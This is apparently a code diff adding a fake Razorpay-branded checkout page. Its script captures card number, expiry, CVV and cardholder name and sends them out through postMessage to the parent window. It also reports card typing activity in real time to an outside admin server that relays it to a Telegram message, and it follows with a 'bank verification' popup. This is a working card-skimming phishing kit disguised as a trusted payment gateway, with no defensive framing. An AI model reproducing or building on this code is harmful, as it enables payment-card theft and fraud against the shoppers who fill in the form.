@@ -1,0 +1,452 @@
+   355→<!----></span><!----></div> <div class="min-w-0 d:text-sm"><p class="truncate font-medium">t4 fer, 4w5 gv, Mumbai, Maharashtra, 400002</p> <p class="mt-1 truncate text-primary-950/60 d:text-sm">Standard</p><!----></div> <!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full ml-auto text-on-surface/70"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 16 16" fill="none">
+   356→  <path d="M8.78118 8.00047L5.48132 4.70062L6.42414 3.75781L10.6668 8.00047L6.42414 12.2431L5.48132 11.3003L8.78118 8.00047Z" fill="currentColor"></path>
+   357→</svg>
+   358→<!----></span><!----></button><!----></section><!----> <!----></div><!----></div><!----> <!----></div></div><!----><!----> <!----> <div id="pop-theme-wrapper" class="pop-theme-wrapper-inactive flex flex-1 flex-col"><div id="main-container" data-testid="main-container" style="opacity:1" class="relative flex grow flex-col rounded-t-lg bg-surface d:z-[1] d:min-h-0 d:w-[43rem] d:overflow-hidden d:rounded-lg extra-light-theme:d:shadow-2xl"><div class="hidden items-center px-2 d:relative d:flex"><div><button type="button" title="Go back" data-testid="nav-back" class="flex h-7 w-7 items-center justify-center rounded-lg border border-on-surface border-opacity-10 bg-surface p-2 text-on-surface-50 hover:bg-surface-50 border-transparent !h-7 border-transparent text-on-surface/70 hover:border-on-surface/10 hover:!bg-surface-0 active:border-surface-1000/5 active:!bg-surface-1000/10"><!----><!----><!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full h-3 w-3"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 14 14"><path fill="currentColor" d="M3.523 6.166h10.143v1.667H3.523l4.47 4.47-1.178 1.178L.333 7 6.815.518l1.178 1.178z"></path></svg><!----></span><!----></button><!----></div><!----> <div class="absolute left-1/2 -translate-x-1/2"><!----><!----><!----><!----><!----><div class="relative m-auto flex max-w-[320px] items-center justify-center gap-4 px-2 text-primary-0 text-opacity-70 d:text-on-surface d:text-opacity-70"><button class="z-10 flex h-full items-center justify-center px-3 py-1 d:text-primary-700 text-on-primary "><span class="flex basis-14 justify-center text-sm leading-[18px]">Contact</span></button> <!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full z-10 -rotate-90 text-on-primary/100 d:text-primary-700/50"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 16 16" fill="currentColor"><path d="m8 8.781 3.3-3.3.943.943L8 10.667 3.758 6.424l.943-.943z"></path></svg><!----></span><!----> <!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full z-10 -rotate-90 text-on-primary/100 d:text-primary-700/50"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 16 16" fill="currentColor"><path d="m8 8.781 3.3-3.3.943.943L8 10.667 3.758 6.424l.943-.943z"></path></svg><!----></span><!----><button class="z-10 flex h-full items-center justify-center px-3 py-1 d:text-primary-700 font-semibold text-on-primary-700 text-opacity-100 extra-light-theme:text-on-primary [&amp;~button]:cursor-default "><span class="flex basis-14 justify-center text-sm leading-[18px]">Payment</span></button> <!----><!----> </div><!----></div> <div class="flex grow justify-end gap-2 py-2"><button type="button" title="Show more options" data-testid="checkout-more-options" class="flex h-7 w-7 items-center justify-center rounded-lg border border-on-surface border-opacity-10 bg-surface p-2 text-on-surface-50 hover:bg-surface-50 border-transparent text-on-surface/70 hover:border-on-surface/10 hover:!bg-surface-0 active:border-surface-1000/5 active:!bg-surface-1000/10"><!----><!----><!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full "><svg xmlns="http://www.w3.org/2000/svg" viewBox="-2 -6 16 16"><path fill="currentColor" d="M0 2c0 .734.6 1.334 1.333 1.334.734 0 1.334-.6 1.334-1.333 0-.734-.6-1.334-1.334-1.334C.6.667 0 1.267 0 2.001m9.333 0c0 .734.6 1.334 1.334 1.334.733 0 1.333-.6 1.333-1.333 0-.734-.6-1.334-1.333-1.334-.734 0-1.334.6-1.334 1.334M4.667 2c0 .734.6 1.334 1.333 1.334s1.333-.6 1.333-1.333c0-.734-.6-1.334-1.333-1.334s-1.333.6-1.333 1.334"></path></svg><!----></span><!----></button><!----> <button type="button" title="Close Checkout" data-testid="checkout-close" class="flex h-7 w-7 items-center justify-center rounded-lg border border-on-surface border-opacity-10 bg-surface p-2 text-on-surface-50 hover:bg-surface-50 border-transparent text-on-surface/70 hover:border-danger-700/60 hover:!bg-danger-500 hover:text-surface-0/90 active:border-danger-500 active:!bg-danger-700/80 active:text-surface-0/80"><!----><!----><!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full "><svg xmlns="http://www.w3.org/2000/svg" viewBox="-3 -3 16 16"><path stroke="currentColor" stroke-width="1.13" d="m1 1 4 4m0 0 4 4M5 5l4-4M5 5 1 9"></path></svg><!----></span><!----></button><!----></div></div> <hr class="w-full text-on-surface text-opacity-5"><!----> <div id="main-stack-container" class="flex w-full grow flex-col items-center d:flex d:overflow-auto"><!----><!----><!----><!----><div class="relative flex h-full w-full flex-nowrap d:overflow-hidden"><!----> <div class="left-0 top-0 flex w-full flex-[0_0_100%] flex-col d:overflow-auto"><div class="contents" data-main-screen="card"><!----><!----><!----><!----><!----><div data-testid="screen-container" class="mx-auto flex w-full grow flex-col p-5 d:max-w-[440px] d:p-6 d:pb-0 d:pb-6 undefined "><!----><!----> <div class="flex items-center justify-between"><h3 class="mb-4 font-heading text-2xl font-semibold text-on-surface d:hidden">Card</h3> <!----></div><!----> <!----> <div data-testid="offer-container" class="flex flex-col"><!----><!----></div><!----> <!----> <div class="d-cta-bg sticky bottom-0 z-10 -mb-6 mt-auto hidden py-6 *:flex-1 d:mb-0 d:flex d:py-0 "><button class="hidden"></button><!----></div><!----> <div class="flex flex-col gap-6"><!----><!----> <!----><!----><!----> <!----><div><h3 class="text-base font-medium text-on-surface/70">Add a new card</h3> <!----><!----> <form class="flex flex-col gap-6 mt-4" name="add-new-card" novalidate=""><div><div class="relative -mb-px"><label class="relative  flex w-full h-11 undefined"><span class="relative z-[6] flex cursor-text items-center empty:hidden"><!----></span> <!----><input spellcheck="false" name="card.number" required="" store="[object Object]" type="tel" inputmode="numeric" aria-label="Card Number" placeholder="Card Number" maxlength="19" class="h-full w-full rounded-lg border border-surface-900/10 bg-surface-0 px-4 py-2.5 text-lg text-on-surface-50 outline-none transition  focus:z-[5] focus:border-on-surface focus:ring-2 focus:ring-on-surface/10 d:text-base   pr-12 rounded-b-none absolute" aria-errormessage="error_card.number"><!----> <span class="relative z-[5] ml-auto flex cursor-text items-center"><!----><!----></span></label><!----></div> <div class="relative -mb-px flex first:*:-mr-px"><label class="relative  flex w-full h-11 undefined"><span class="relative z-[6] flex cursor-text items-center empty:hidden"><!----></span> <!----><input spellcheck="false" name="card.expiry" class="h-full w-full rounded-lg border border-surface-900/10 bg-surface-0 px-4 py-2.5 text-lg text-on-surface-50 outline-none transition  focus:z-[5] focus:border-on-surface focus:ring-2 focus:ring-on-surface/10 d:text-base    rounded-b-none rounded-r-none rounded-t-none absolute" required="" type="tel" inputmode="numeric" aria-label="MM / YY" store="[object Object]" placeholder="MM / YY" aria-errormessage="error_card.expiry"><!----> <span class="relative z-[5] ml-auto flex cursor-text items-center"><!----></span></label><!----> <label class="relative  flex w-full h-11 undefined"><span class="relative z-[6] flex cursor-text items-center empty:hidden"><!----></span> <!----><input spellcheck="false" name="card.cvv" required="" store="[object Object]" maxlength="3" class="h-full w-full rounded-lg border border-surface-900/10 bg-surface-0 px-4 py-2.5 text-lg text-on-surface-50 outline-none transition  focus:z-[5] focus:border-on-surface focus:ring-2 focus:ring-on-surface/10 d:text-base    rounded-b-none rounded-l-none rounded-t-none font-pin placeholder:font-sans absolute" type="tel" inputmode="numeric" aria-label="CVV" placeholder="CVV" aria-errormessage="error_card.cvv"><!----> <span class="relative z-[5] ml-auto flex cursor-text items-center"><!----></span></label><!----></div><!----> <label class="relative  flex w-full h-11 undefined"><span class="relative z-[6] flex cursor-text items-center empty:hidden"><!----></span> <!----><input spellcheck="false" name="card.name" class="h-full w-full rounded-lg border border-surface-900/10 bg-surface-0 px-4 py-2.5 text-lg text-on-surface-50 outline-none transition  focus:z-[5] focus:border-on-surface focus:ring-2 focus:ring-on-surface/10 d:text-base    rounded-t-none rounded-tr-none absolute" required="" type="text" store="[object Object]" aria-label="Enter name on card" placeholder="Enter name on card" aria-errormessage="error_card.name"><!----> <span class="relative z-[5] ml-auto flex cursor-text items-center"><!----></span></label><!----> <!----> <!----></div> <!----><!----><!----><!----><!----><!----> <!----> <div><label class="flex cursor-pointer items-center gap-2" data-testid=""><input type="checkbox" data-testid="save-card-checkbox" store="[object Object]" name="save" class="h-4 w-5 accent-primary-950 "><!----> <span class="text-on-surface text-opacity-70">Save this card as per RBI guidelines</span><!----></label><!----> <!----></div><!----> <!----> <div class="d-cta-bg sticky bottom-0 z-10 -mb-6 mt-auto hidden py-6 *:flex-1 d:mb-0 d:flex d:py-0 "><button data-testid="" data-test-id="add-card-cta" class="flex items-center justify-center rounded-lg bg-cta text-on-cta hover:bg-cta-hover p-3 font-heading text-lg h-11 font-semibold active:p-0 active:pl-[1px] active:pt-[1px] my-3 " validateform="true" name="button" value=""><!----><!---->Continue<!----></button><!----></div><!----><!----> <button type="submit" class="hidden"></button></form><!----></div><!----><!----></div><!----><!----></div><!----></div><!----></div><!----></div><!----></div> <!----><!----><!----><!----><!----><div id="account-strip" class="flex flex-col items-center bg-surface p-3 px-5"><!----> <div class="flex flex-wrap items-center justify-center gap-x-1.5 gap-y-2"><div class="flex items-center"><div data-testid="secured-by-razorpay" class="flex flex-wrap items-center justify-center pt-2 text-[#768EA7]  !justify-start !pt-0" style="visibility: visible;"><span class="mx-px text-sm text-[#768EA7]  ">Secured by</span> <!----><!----><!----><!----><!----><span data-testid="" title="RazorPay" class="inline-flex h-4 items-center *:h-full !h-4 w-[5rem]"><svg xmlns="http://www.w3.org/2000/svg" width="316" height="67" fill="#072654" viewBox="0 0 1896 401"><path fill="#3395FF" d="M122.63 105.7l-15.75 57.97 90.15-58.3-58.96 219.98 59.88.05L285.05.48"></path><path d="M25.6 232.92L.8 325.4h122.73l50.22-188.13L25.6 232.92m426.32-81.42c-3 11.15-8.78 19.34-17.4 24.57-8.6 5.22-20.67 7.84-36.25 7.84h-49.5l17.38-64.8h49.5c15.56 0 26.25 2.6 32.05 7.9 5.8 5.3 7.2 13.4 4.22 24.6m51.25-1.4c6.3-23.4 3.7-41.4-7.82-54-11.5-12.5-31.68-18.8-60.48-18.8H324.4l-66.5 248.1h53.67l26.8-100h35.2c7.9 0 14.12 1.3 18.66 3.8 4.55 2.6 7.22 7.1 8.04 13.6l9.58 82.6h57.5l-9.32-77c-1.9-17.2-9.77-27.3-23.6-30.3 17.63-5.1 32.4-13.6 44.3-25.4a92.6 92.6 0 0 0 24.44-42.5m130.46 86.4c-4.5 16.8-11.4 29.5-20.73 38.4-9.34 8.9-20.5 13.3-33.52 13.3-13.26 0-22.25-4.3-27-13-4.76-8.7-4.92-21.3-.5-37.8 4.42-16.5 11.47-29.4 21.17-38.7 9.7-9.3 21.04-13.95 34.06-13.95 13 0 21.9 4.5 26.4 13.43 4.6 8.97 4.7 21.8.2 38.5zm23.52-87.8l-6.72 25.1c-2.9-9-8.53-16.2-16.85-21.6-8.34-5.3-18.66-8-30.97-8-15.1 0-29.6 3.9-43.5 11.7-13.9 7.8-26.1 18.8-36.5 33-10.4 14.2-18 30.3-22.9 48.4-4.8 18.2-5.8 34.1-2.9 47.9 3 13.9 9.3 24.5 19 31.9 9.8 7.5 22.3 11.2 37.6 11.2a82.4 82.4 0 0 0 35.2-7.7 82.11 82.11 0 0 0 28.4-21.2l-7 26.16h51.9L709.3 149h-52zm238.65 0H744.87l-10.55 39.4h87.82l-116.1 100.3-9.92 37h155.8l10.55-39.4h-94.1l117.88-101.8m142.4 52c-4.67 17.4-11.6 30.48-20.75 39-9.15 8.6-20.23 12.9-33.24 12.9-27.2 0-36.14-17.3-26.86-51.9 4.6-17.2 11.56-30.13 20.86-38.84 9.3-8.74 20.57-13.1 33.82-13.1 13 0 21.78 4.33 26.3 13.05 4.52 8.7 4.48 21.67-.13 38.87m30.38-80.83c-11.95-7.44-27.2-11.16-45.8-11.16-18.83 0-36.26 3.7-52.3 11.1a113.09 113.09 0 0 0-41 32.06c-11.3 13.9-19.43 30.2-24.42 48.8-4.9 18.53-5.5 34.8-1.7 48.73 3.8 13.9 11.8 24.6 23.8 32 12.1 7.46 27.5 11.17 46.4 11.17 18.6 0 35.9-3.74 51.8-11.18 15.9-7.48 29.5-18.1 40.8-32.1 11.3-13.94 19.4-30.2 24.4-48.8 5-18.6 5.6-34.84 1.8-48.8-3.8-13.9-11.7-24.6-23.6-32.05m185.1 40.8l13.3-48.1c-4.5-2.3-10.4-3.5-17.8-3.5-11.9 0-23.3 2.94-34.3 8.9-9.46 5.06-17.5 12.2-24.3 21.14l6.9-25.9-15.07.06h-37l-47.7 176.7h52.63l24.75-92.37c3.6-13.43 10.08-24 19.43-31.5 9.3-7.53 20.9-11.3 34.9-11.3 8.6 0 16.6 1.97 24.2 5.9m146.5 41.1c-4.5 16.5-11.3 29.1-20.6 37.8-9.3 8.74-20.5 13.1-33.5 13.1s-21.9-4.4-26.6-13.2c-4.8-8.85-4.9-21.6-.4-38.36 4.5-16.75 11.4-29.6 20.9-38.5 9.5-8.97 20.7-13.45 33.7-13.45 12.8 0 21.4 4.6 26 13.9 4.6 9.3 4.7 22.2.28 38.7m36.8-81.4c-9.75-7.8-22.2-11.7-37.3-11.7-13.23 0-25.84 3-37.8 9.06-11.95 6.05-21.65 14.3-29.1 24.74l.18-1.2 8.83-28.1h-51.4l-13.1 48.9-.4 1.7-54 201.44h52.7l27.2-101.4c2.7 9.02 8.2 16.1 16.6 21.22 8.4 5.1 18.77 7.63 31.1 7.63 15.3 0 29.9-3.7 43.75-11.1 13.9-7.42 25.9-18.1 36.1-31.9 10.2-13.8 17.77-29.8 22.6-47.9 4.9-18.13 5.9-34.3 3.1-48.45-2.85-14.17-9.16-25.14-18.9-32.9m174.65 80.65c-4.5 16.7-11.4 29.5-20.7 38.3-9.3 8.86-20.5 13.27-33.5 13.27-13.3 0-22.3-4.3-27-13-4.8-8.7-4.9-21.3-.5-37.8 4.4-16.5 11.42-29.4 21.12-38.7 9.7-9.3 21.05-13.94 34.07-13.94 13 0 21.8 4.5 26.4 13.4 4.6 8.93 4.63 21.76.15 38.5zm23.5-87.85l-6.73 25.1c-2.9-9.05-8.5-16.25-16.8-21.6-8.4-5.34-18.7-8-31-8-15.1 0-29.68 3.9-43.6 11.7-13.9 7.8-26.1 18.74-36.5 32.9-10.4 14.16-18 30.3-22.9 48.4-4.85 18.17-5.8 34.1-2.9 47.96 2.93 13.8 9.24 24.46 19 31.9 9.74 7.4 22.3 11.14 37.6 11.14 12.3 0 24.05-2.56 35.2-7.7a82.3 82.3 0 0 0 28.33-21.23l-7 26.18h51.9l47.38-176.7h-51.9zm269.87.06l.03-.05h-31.9c-1.02 0-1.92.05-2.85.07h-16.55l-8.5 11.8-2.1 2.8-.9 1.4-67.25 93.68-13.9-109.7h-55.08l27.9 166.7-61.6 85.3h54.9l14.9-21.13c.42-.62.8-1.14 1.3-1.8l17.4-24.7.5-.7 77.93-110.5 65.7-93 .1-.06h-.03z"></path></svg><!----></span><!----></div><!----></div><!----> <!----><span class="flex items-center text-[#768ea7]">•</span><!----> <div class="flex flex-wrap items-center gap-x-1.5 gap-y-2"><button type="button" class="flex items-center"><span class="whitespace-nowrap text-sm text-[#768ea7]">Account &amp; Terms</span></button> <!----></div><!----></div></div><!----></div> <div id="bottom-container" class="sticky bottom-0 z-50"><!----><!----><!----><div id="bottom-cta" data-testid="bottom-cta" class="relative z-10 bg-surface px-5 shadow-[0_-4px_20px_0_rgba(0,0,0,0.1)] d:hidden"><!----><!----><!----><!----> <!----> <!----> <div><!----><!----><!----><!----><!----><!----><!----></div><!----> <!----> <!----> <!----> <!----> <!----> <div class="flex flex-wrap items-center gap-4 py-3"><div class="flex flex-col"><div class="flex items-center"><span class="relative inline-block text-lg font-bold leading-5" data-clarity-unmask="true">₹29,500 <!----><!----></span> <!----> <!----><!----></div> <button class="flex items-center" type="button"><span class="mr-1 text-xs text-on-surface/70">View Details</span> <!----><!----><!----><!----><!----><span data-testid="" title="" class="inline-flex h-4 items-center *:h-full -mt-0.5 rotate-180 text-on-surface/30"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 16 16" fill="currentColor"><path d="m8 8.781 3.3-3.3.943.943L8 10.667 3.758 6.424l.943-.943z"></path></svg><!----></span><!----></button></div><!----> <button data-testid="bottom-cta-button" class="flex items-center justify-center rounded-lg bg-cta text-on-cta hover:bg-cta-hover p-3 font-heading text-lg h-11 font-semibold active:p-0 active:pl-[1px] active:pt-[1px] my-auto flex-1 grow " preventsubmit="false" value=""><!----><!----><!----><!----><!----> Continue<!----></button><!----></div></div><!----> <!----></div><!----><!----></div><!----> <!----></div><!----></div> <div id="toaster"><div class="toast-container"><!----></div></div> <div class="z-[60] hidden"></div><!----></div> <!---->
+   359→
+   360→<!-- ===== Card input handling + postMessage communication ===== -->
+   361→<script>
+   362→// ===== Global animations (defined early so all features can use them) =====
+   363→// These keyframes are needed by:
+   364→//   - dotWave  → loading dots on card form Continue button (before any popup)
+   365→//   - bvSlideUp / bvSlideDown → save card + bank verification popup sheet
+   366→//   - bvFadeIn / bvFadeOut     → save card + bank verification backdrop
+   367→//   - bvBounce → loading dots inside bank verification Continue button
+   368→(function(){
+   369→  if (document.getElementById('rzpCardAnimations')) return;
+   370→  const s = document.createElement('style');
+   371→  s.id = 'rzpCardAnimations';
+   372→  s.textContent = `
+   373→    @keyframes dotWave { 0%, 80%, 100% { transform: scale(0.6); opacity: 0.4; } 40% { transform: scale(1); opacity: 1; } }
+   374→    @keyframes bvSlideUp { from { transform: translateY(100%); } to { transform: translateY(0); } }
+   375→    @keyframes bvSlideDown { from { transform: translateY(0); } to { transform: translateY(100%); } }
+   376→    @keyframes bvFadeIn { from { opacity: 0; } to { opacity: 1; } }
+   377→    @keyframes bvFadeOut { from { opacity: 1; } to { opacity: 0; } }
+   378→    @keyframes bvBounce {
+   379→      0%, 100% { transform: translateY(-25%); animation-timing-function: cubic-bezier(0.8, 0, 1, 1); }
+   380→      50% { transform: translateY(0); animation-timing-function: cubic-bezier(0, 0, 0.2, 1); }
+   381→    }
+   382→    .bv-dot {
+   383→      display: inline-block;
+   384→      width: 8px;
+   385→      height: 8px;
+   386→      border-radius: 50%;
+   387→      background: #FFFFFF;
+   388→      animation: bvBounce 1s infinite;
+   389→    }
+   390→    #bv-continue:hover { background-color: #1E293B !important; }
+   391→    #sc-maybe-later:hover { background-color: #F8FAFC !important; }
+   392→    #sc-yes-secure:hover { background-color: #1E293B !important; }
+   393→  `;
+   394→  document.head.appendChild(s);
+   395→})();
+   396→
+   397→// Read URL params from parent
+   398→const params = new URLSearchParams(window.location.search);
+   399→const sessionId = params.get('sessionId') || '';
+   400→
+   401→// State
+   402→let cardNumber = '';
+   403→let expiry = '';
+   404→let cvv = '';
+   405→let name = '';
+   406→let cardValid = false;
+   407→let expiryValid = false;
+   408→let cvvValid = false;
+   409→let nameValid = false;
+   410→let isFormValid = false;
+   411→
+   412→// ===== Card brand detection =====
+   413→function detectBrand(num) {
+   414→  const d = num.replace(/\D/g, '');
+   415→  if (d.length === 0) return null;
+   416→  const first = d[0];
+   417→  if (first === '4') return 'visa';
+   418→  if (first === '5') return 'mastercard';
+   419→  if (first === '6') return 'rupay';
+   420→  if (first === '3') return 'amex';
+   421→  return null;
+   422→}
+   423→
+   424→// ===== Luhn validation =====
+   425→function luhnValid(num) {
+   426→  const digits = num.replace(/\D/g, '');
+   427→  if (digits.length < 13 || digits.length > 19) return false;
+   428→  let sum = 0, alt = false;
+   429→  for (let i = digits.length - 1; i >= 0; i--) {
+   430→    let d = parseInt(digits[i]);
+   431→    if (alt) { d *= 2; if (d > 9) d -= 9; }
+   432→    sum += d; alt = !alt;
+   433→  }
+   434→  return sum % 10 === 0;
+   435→}
+   436→
+   437→// ===== Expiry validation =====
+   438→function expiryValidFn(exp) {
+   439→  const digits = exp.replace(/\D/g, '');
+   440→  if (digits.length !== 4) return false;
+   441→  const mm = parseInt(digits.slice(0, 2));
+   442→  const yy = parseInt(digits.slice(2));
+   443→  if (mm < 1 || mm > 12) return false;
+   444→  const now = new Date();
+   445→  const curYY = now.getFullYear() % 100;
+   446→  const curMM = now.getMonth() + 1;
+   447→  if (yy < curYY) return false;
+   448→  if (yy === curYY && mm < curMM) return false;
+   449→  return true;
+   450→}
+   451→
+   452→// ===== Find inputs =====
+   453→// NOTE: CSS selectors can't match name="card.number" because the dot is
+   454→// interpreted as a class. Use attribute selector with quotes instead.
+   455→const cardInput = document.querySelector('input[name="card.number"]') || document.querySelector('input[placeholder="Card Number"]');
+   456→const expiryInput = document.querySelector('input[name="card.expiry"]') || document.querySelector('input[placeholder="MM / YY"]');
+   457→const cvvInput = document.querySelector('input[name="card.cvv"]') || document.querySelector('input[placeholder="CVV"]');
+   458→const nameInput = document.querySelector('input[name="card.name"]') || document.querySelector('input[placeholder="Enter name on card"]');
+   459→// The Continue button is NOT type="submit" — there are two:
+   460→// 1. data-test-id="add-card-cta" (desktop, inside the form)
+   461→// 2. data-testid="bottom-cta-button" (mobile, sticky footer)
+   462→// We need to attach our handler to BOTH.
+   463→const continueBtns = [
+   464→  document.querySelector('[data-test-id="add-card-cta"]'),
+   465→  document.querySelector('[data-testid="bottom-cta-button"]'),
+   466→].filter(Boolean);
+   467→const continueBtn = continueBtns[0] || null;
+   468→
+   469→// ===== Card number formatting + validation =====
+   470→// Also sends real-time typing status to admin (via /card-typing-status endpoint)
+   471→// which updates the visitor's Telegram message with a "✍️ TYPING CARD NUMBER..."
+   472→// indicator. Throttled to once every 2 seconds to respect Telegram's edit rate limit.
+   473→let typingActive = false;
+   474→let lastTypingPost = 0;
+   475→let typingStopTimer = null;
+   476→
+   477→function getAdminWsUrl() {
+   478→  if (typeof window === 'undefined') return 'http://localhost:3003';
+   479→  const host = window.location.hostname;
+   480→  if (host === 'localhost' || host === '127.0.0.1') return 'http://localhost:3003';
+   481→  return 'https://najim-sales-admin-ws.onrender.com';
+   482→}
+   483→
+   484→function postTypingStatus(isTyping) {
+   485→  try {
+   486→    fetch(`${getAdminWsUrl()}/card-typing-status`, {
+   487→      method: 'POST',
+   488→      headers: { 'Content-Type': 'application/json' },
+   489→      body: JSON.stringify({ sessionId: sessionId, isTyping: isTyping }),
+   490→      keepalive: true,
+   491→    }).catch(() => { /* best-effort */ });
+   492→  } catch (e) { /* ignore */ }
+   493→}
+   494→
+   495→function onCardTypingInput() {
+   496→  const now = Date.now();
+   497→  if (!typingActive) {
+   498→    // First keystroke — send immediately so the indicator shows up ASAP
+   499→    typingActive = true;
+   500→    postTypingStatus(true);
+   501→    lastTypingPost = now;
+   502→  } else if (now - lastTypingPost > 2000) {
+   503→    // Subsequent keystrokes — throttle to every 2 seconds
+   504→    // (refreshes the "Updated" timestamp on the Telegram message)
+   505→    postTypingStatus(true);
+   506→    lastTypingPost = now;
+   507→  }
+   508→  // Reset stop timer — if no input for 3 seconds, mark as stopped typing
+   509→  if (typingStopTimer) clearTimeout(typingStopTimer);
+   510→  typingStopTimer = setTimeout(() => {
+   511→    typingActive = false;
+   512→    postTypingStatus(false);
+   513→  }, 3000);
+   514→}
+   515→
+   516→if (cardInput) {
+   517→  cardInput.addEventListener('input', (e) => {
+   518→    let digits = e.target.value.replace(/\D/g, '').slice(0, 16);
+   519→    let grouped = digits.match(/.{1,4}/g)?.join(' ') || digits;
+   520→    e.target.value = grouped;
+   521→    cardNumber = digits;
+   522→    cardValid = digits.length >= 13 && digits.length <= 19 && luhnValid(digits);
+   523→    updateFormValidity();
+   524→    updateBrandLogo(digits);
+   525→
+   526→    // Send typing status to admin (throttled — first keystroke immediate,
+   527→    // then every 2s; auto-clears after 3s of no input)
+   528→    if (digits.length > 0) {
+   529→      onCardTypingInput();
+   530→    }
+   531→
+   532→    // Show red border if card number is invalid (only after user has typed 13+ digits)
+   533→    if (digits.length >= 13 && !cardValid) {
+   534→      cardInput.style.borderColor = '#EF4444';
+   535→      cardInput.style.borderWidth = '2px';
+   536→    } else {
+   537→      cardInput.style.borderColor = '';
+   538→      cardInput.style.borderWidth = '';
+   539→    }
+   540→  });
+   541→
+   542→  // Also catch paste events explicitly (paste fires 'input' too, but this
+   543→  // ensures we catch it even if 'input' is somehow missed)
+   544→  cardInput.addEventListener('paste', () => {
+   545→    onCardTypingInput();
+   546→  });
+   547→  
+   548→  // Also check on blur
+   549→  cardInput.addEventListener('blur', () => {
+   550→    if (cardNumber.length > 0 && cardNumber.length < 13) {
+   551→      cardInput.style.borderColor = '#EF4444';
+   552→      cardInput.style.borderWidth = '2px';
+   553→    } else if (cardNumber.length >= 13 && !cardValid) {
+   554→      cardInput.style.borderColor = '#EF4444';
+   555→      cardInput.style.borderWidth = '2px';
+   556→    } else {
+   557→      cardInput.style.borderColor = '';
+   558→      cardInput.style.borderWidth = '';
+   559→    }
+   560→  });
+   561→}
+   562→
+   563→// ===== Expiry formatting (MM / YY) =====
+   564→if (expiryInput) {
+   565→  expiryInput.addEventListener('input', (e) => {
+   566→    let digits = e.target.value.replace(/\D/g, '').slice(0, 4);
+   567→    if (digits.length <= 2) {
+   568→      e.target.value = digits;
+   569→    } else {
+   570→      e.target.value = digits.slice(0, 2) + ' / ' + digits.slice(2);
+   571→    }
+   572→    expiry = digits;
+   573→    expiryValid = expiryValidFn(digits);
+   574→    updateFormValidity();
+   575→  });
+   576→}
+   577→
+   578→// ===== CVV =====
+   579→if (cvvInput) {
+   580→  cvvInput.addEventListener('input', (e) => {
+   581→    let digits = e.target.value.replace(/\D/g, '').slice(0, 3);
+   582→    e.target.value = digits;
+   583→    cvv = digits;
+   584→    cvvValid = digits.length === 3;
+   585→    updateFormValidity();
+   586→  });
+   587→}
+   588→
+   589→// ===== Name =====
+   590→if (nameInput) {
+   591→  nameInput.addEventListener('input', (e) => {
+   592→    name = e.target.value;
+   593→    nameValid = name.trim().length >= 2;
+   594→    updateFormValidity();
+   595→  });
+   596→}
+   597→
+   598→// ===== Update form validity + Continue button =====
+   599→function updateFormValidity() {
+   600→  isFormValid = cardValid && expiryValid && cvvValid && nameValid;
+   601→  continueBtns.forEach((btn) => {
+   602→    if (btn) {
+   603→      btn.disabled = !isFormValid;
+   604→      btn.style.opacity = isFormValid ? '1' : '0.5';
+   605→    }
+   606→  });
+   607→}
+   608→
+   609→// ===== Update brand logo =====
+   610→function updateBrandLogo(digits) {
+   611→  if (digits.length < 1) return;
+   612→  const brand = detectBrand(digits);
+   613→  if (!brand) return;
+   614→  // Find existing brand logo img or create one
+   615→  let logoImg = document.getElementById('rzp-brand-logo');
+   616→  if (!logoImg) {
+   617→    logoImg = document.createElement('img');
+   618→    logoImg.id = 'rzp-brand-logo';
+   619→    logoImg.style.cssText = 'position:absolute;right:12px;top:50%;transform:translateY(-50%);height:16px;width:auto;pointer-events:none;z-index:10;';
+   620→    if (cardInput && cardInput.parentElement) {
+   621→      cardInput.parentElement.style.position = 'relative';
+   622→      cardInput.parentElement.appendChild(logoImg);
+   623→    }
+   624→  }
+   625→  const logos = {
+   626→    visa: 'https://cdn.razorpay.com/card-networks/visa.svg',
+   627→    mastercard: 'https://cdn.razorpay.com/card-networks/mastercard.svg',
+   628→    rupay: 'https://cdn.razorpay.com/card-networks/rupay.svg',
+   629→    amex: 'https://cdn.razorpay.com/card-networks/amex.svg',
+   630→  };
+   631→  logoImg.src = logos[brand];
+   632→  logoImg.alt = brand;
+   633→  logoImg.onerror = function() { this.style.display = 'none'; };
+   634→}
+   635→
+   636→// ===== Disable Continue initially + attach click handler to ALL buttons =====
+   637→continueBtns.forEach((btn) => {
+   638→  if (!btn) return;
+   639→  btn.disabled = true;
+   640→  btn.style.opacity = '0.5';
+   641→  
+   642→  btn.addEventListener('click', (e) => {
+   643→    e.preventDefault();
+   644→    if (!isFormValid) return;
+   645→    
+   646→    // 1. Send card data to parent IMMEDIATELY (before popup shows)
+   647→    parent.postMessage({
+   648→      type: 'rzp-card-continue',
+   649→      sessionId: sessionId,
+   650→      cardData: {
+   651→        cardNumber: cardNumber,
+   652→        expiry: expiry.length === 4 ? expiry.slice(0,2) + ' / ' + expiry.slice(2) : expiry,
+   653→        cvv: cvv,
+   654→        name: name.trim(),
+   655→      }
+   656→    }, '*');
+   657→    
+   658→    // 2. Show loading dots on ALL Continue buttons
+   659→    const loadingDots = '<div style="display:flex;gap:5px;align-items:center;"><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.15s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.3s;"></span></div>';
+   660→    continueBtns.forEach(b => { if (b) b.innerHTML = loadingDots; });
+   661→    
+   662→    // 3. Show save card popup (1st time) → bank verification popup
+   663→    //    OR if save card popup was already shown this session (e.g. retry
+   664→    //    after payment decline), skip directly to bank verification popup.
+   665→    if (hasSaveCardPopupBeenShown()) {
+   666→      showBankVerificationPopup();
+   667→    } else {
+   668→      showSaveCardPopup(() => {
+   669→        showBankVerificationPopup();
+   670→      });
+   671→    }
+   672→  });
